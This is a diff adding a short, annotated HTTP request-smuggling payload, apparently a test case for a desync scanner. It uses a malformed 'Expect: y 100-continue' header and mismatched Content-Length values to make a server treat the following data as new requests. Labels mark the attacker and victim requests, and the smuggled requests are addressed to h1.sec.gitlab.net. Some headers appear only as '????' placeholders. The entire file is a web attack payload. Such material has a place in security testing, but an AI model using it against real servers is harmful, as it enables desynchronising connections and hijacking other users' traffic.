@@ -1,0 +1,21 @@
+{[!!!attacker!!!]GET / HTTP/1.1
+Content-Length: 52[!!!hidden - forgets after 100 continue resp!!!]
+Expect: y 100-continue[!!!visible - bad implmeentation!!!]
+
+}[!!!recv 100 continue response!!!][!!!forget next data is body!!!]{[!!!attacker!!!]GET / HTTP/1.1
+Content-Length: 86
+????: ??????
+
+GET / HTTP/1.1
+Host: h1.sec.gitlab.net
+
+GET / HTTP/1.1
+Host: h1.sec.gitlab.net
+
+}{[!!!victim!!!]GET /??? HTTP/1.1
+????: ??????
+
+}{[!!!attacker!!!]GET / HTTP/1.1
+????: ??????
+
+}{
